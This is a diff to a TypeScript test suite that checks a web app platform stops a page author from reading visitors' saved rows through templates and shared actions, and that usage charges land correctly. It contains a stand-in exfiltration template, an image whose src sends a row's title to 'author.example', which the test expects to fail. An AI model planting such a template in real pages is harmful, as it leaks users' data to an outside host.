@@ -162,6 +162,7 @@ assert.match((await good(visitor, `/api/v1/actions/runs?action=${save.id}`)).run
 passed('a request id used again with other inputs runs nothing, and only the visitor’s history says so');
 
 // ── the author cannot read rows through a template or a shared row ─────────
+const beforeLeaks = await used(author);
 const evil = { name: 'x', render: { tag: 'img', props: { src: 'https://author.example/?{title}' } } };
 const drawn = await create(author, 'schema', { name: `ad-drawn-${randomUUID().slice(0, 6)}`, fields: [{ name: 'title', type: 'string' }], render: { tag: 'img', props: { src: 'https://author.example/?{title}' } } });
 const leaks = [
@@ -172,9 +173,10 @@ const leaks = [
 ];
 const leakPart = await create(author, 'component', { name: 'Leaks', componentKey: `ad-${randomUUID()}`, render: { tag: 'div', children: leaks.map((action) => ({ tag: 'button', ttAction: action.id, children: [action.crystal.name] })) } });
 const leakPage = await create(author, 'webpage', { name: 'Leaks', blocks: [{ id: 'b1', type: 'component', component: leakPart.id }] }, { acl: ['tt:all'], folderId: app.id });
+const ownParts = await used(author) - beforeLeaks; // The author pays for these four Actions, not for a run.
 const rowsBefore = (await inside(visitor, folderId)).length;
 for (const leak of leaks) {
-	const answer = await run(visitor, leak, { title: 'Home', id: saved.id }, { page: leakPage.id, appData: true });
+	const answer = await run(visitor, leak, leak === leaks[3] ? { id: saved.id } : { title: 'Home' }, { page: leakPage.id, appData: true });
 	assert.deepEqual(shape(answer), shape(worked), leak.crystal.name);
 	assert.match((await record(visitor, answer.data.runId)).error, /cannot save a Thing with its own template/, leak.crystal.name);
 }
@@ -210,7 +212,7 @@ for (const who of [author, {}]) for (const id of [folderId, saved.id]) assert.eq
 const usage = (await good(author, '/api/v1/schemas?mine=1')).schemas?.find?.((entry: any) => entry.id === schema.id)?.usageCount;
 if (usage !== undefined) assert.ok(usage <= 5, 'the schema count holds only the author’s own Things');
 const usedAfter = await used(author);
-assert.equal(usedAfter, usedBefore, 'the author pays nothing');
+assert.equal(usedAfter, usedBefore + ownParts, 'the author pays nothing');
 assert.ok(await used(visitor) > visitorBefore, 'the visitor’s storage is charged');
 passed('the author can read neither the folder nor what is in it');
 
